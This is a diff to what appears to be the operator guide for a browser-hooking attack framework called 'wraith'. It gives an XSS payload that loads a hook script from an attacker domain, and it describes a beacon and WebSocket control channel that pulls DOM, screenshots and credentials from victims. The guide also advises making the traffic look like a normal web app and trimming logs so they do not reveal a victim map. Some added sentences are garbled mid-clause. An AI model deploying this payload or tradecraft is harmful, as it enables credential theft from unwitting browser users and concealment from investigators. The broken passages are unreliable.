@@ -12,7 +12,10 @@ routes that are up**, not secrecy of the payload.
 ## What a hooked victim's browser does (the wire signal)
 
 1. `GET https://<domain>/hook.js` — one small script fetch.
-2. One long-lived `wss://<domain>/ws/hook` WebSocket (15s ping/pong cadence,
+2. `GET https://<domain>/beacon?id=…&o=…` — one-shot image beacon the instant
+   the payload fires (proof-of-fire that survives WS-blocked networks; it lands
+   in the access log like any other page view).
+3. One long-lived `wss://<domain>/ws/hook` WebSocket (15s ping/pong cadence,
    otherwise quiet; data flows only when you deploy something).
 
 That is exactly the traffic shape of any modern web app's own WebSocket —
@@ -81,6 +84,16 @@ Your payload: `"><script src="https://YOUR_DOMAIN/hook.js"></script>`
 - Note the op window; `data/sessions.json` (plaintext: DOM, screenshots,
   credentials) lives on the VPS — treat the box as the trust boundary
   (`chmod 600`, firewall on, SSH keys only).
+- **Scripted operators**: the preferred channel is the
+  `Sec-WebSocket-Protocol` header — `wscat -c wss://<domain>/ws/operator
+  -H "Sec-WebSocket-Protocol: wraith-key, <urlencoded-password>"` (Node `ws`:
+  `new WebSocket(url, ['wraith-key', encodeURIComponent(password)])`) — because
+  in the nginx access log. URL-encode the key so any password is a single
+  valid subprotocol token (RFC 6455 subprotocols can't hold spaces/commas).
+  The legacy `/ws/operator?key=<password>` query channel still works, but it
+  puts the operator password in the request line,
+  vault, not just a victim map. If you must use `?key=`, keep short log
+  retention or strip query strings from `log_format`.
 - Access logs record every `GET /hook.js` and WS upgrade — if the host is ever
   captured, the logs are a victim map. Short retention (logrotate daily +
   compress) is enough for classroom-scale ops.
